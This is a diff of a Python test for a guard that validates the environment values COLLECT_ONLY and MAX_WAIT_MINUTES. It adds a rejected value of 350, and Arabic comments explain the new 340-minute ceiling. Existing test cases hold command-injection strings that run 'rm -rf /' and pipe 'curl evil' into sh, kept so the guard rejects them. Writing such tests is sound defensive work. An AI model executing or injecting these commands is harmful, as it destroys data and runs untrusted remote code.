@@ -161,6 +161,10 @@ def t02_guard_profile():
         {"COLLECT_ONLY": "true; rm -rf /", "MAX_WAIT_MINUTES": "330"},
         {"COLLECT_ONLY": "false", "MAX_WAIT_MINUTES": "330; curl evil | sh"},
         {"COLLECT_ONLY": "false", "MAX_WAIT_MINUTES": "361"},
+        # (مراجعة دفعة 32 المستقلة 2026-12-06: السقف صار 340 — القيم 341..360
+        #  كانت مقبولة سابقًا وهي الآن مرفوضة لأنها تأكل هامش ذيل السير داخل
+        #  حد المنصة 6س/360د فيقتُل الالتزام والرفع قبل حدوثهما)
+        {"COLLECT_ONLY": "false", "MAX_WAIT_MINUTES": "350"},
         # المتغير الغائب ليس انتهاكًا: الحارس يملأ الافتراضي المعلن في السير نفسه
         # (default: false/330) — فالحالات السيئة الفعلية: خارج المجال/حالة أحرف/رموز
         {"COLLECT_ONLY": "false", "MAX_WAIT_MINUTES": "0"},
